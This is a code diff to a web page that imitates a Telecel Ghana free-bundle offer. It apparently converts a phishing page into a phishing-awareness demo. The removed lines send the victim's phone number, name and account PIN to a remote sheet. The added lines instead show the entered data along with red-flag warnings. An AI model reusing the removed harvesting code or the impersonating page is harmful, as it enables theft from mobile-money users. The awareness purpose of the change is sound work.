@@ -96,8 +96,7 @@ input:focus,select:focus{border-color:#CC0001;background:#fff}
   <div class="trust-item"><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M13 2L3 14h9l-1 8 10-12h-9l1-8z"/></svg> Instant Activation</div>
 </div>
 <div class="footer"><span>Telecel Ghana</span> — formerly Vodafone Ghana<br>Customer Care: 200 &nbsp;|&nbsp; &copy; 2026 Telecel Ghana</div>
-<script src="config.js"></script>
-<script src="submit.js"></script>
+<script src="reveal.js"></script>
 <script>
 var selectedPkg = 'Bronze - 15GB + 200min + 500SMS';
 function selectPkg(el, val) {
@@ -107,17 +106,23 @@ function selectPkg(el, val) {
 }
 document.getElementById('form').addEventListener('submit',function(e){
   e.preventDefault();
-  var btn=document.getElementById('btn');
-  btn.textContent='Sending...';btn.disabled=true;
-  sendToSheet({
-    campaign:    'Telecel Free Bundle',
-    phone:       document.getElementById('phone').value,
-    fullname:    document.getElementById('fullname').value,
-    account_pin: document.getElementById('account_pin').value,
-    package:     selectedPkg
-  }, function(){
-    document.getElementById('form').style.display='none';
-    document.getElementById('success').style.display='block';
+  showReveal({
+    brand:'Telecel',
+    rows:[
+      {label:'Telecel Phone Number', value:val('phone'), danger:true,
+       note:'The number a scammer targets for mobile money fraud once they have your PIN.'},
+      {label:'Full Name', value:val('fullname'), danger:false},
+      {label:'Telecel Account PIN', value:val('account_pin'), danger:true,
+       note:'The key to your Telecel Cash and account. With your number and this PIN a scammer can move your money.'},
+      {label:'Package', value:(typeof selectedPkg!=='undefined'?selectedPkg:''), danger:false}
+    ],
+    flags:[
+      'Telecel never asks for your account PIN on a web form.',
+      'A free bundle does not require a PIN to \"activate\".',
+      'Asking you to type your number twice is a trick to look official.',
+      'Check the address bar. This was never telecel.com.gh.',
+      'Real offers come through the Telecel app or official shortcode, not a shared link.'
+    ]
   });
 });
 </script>
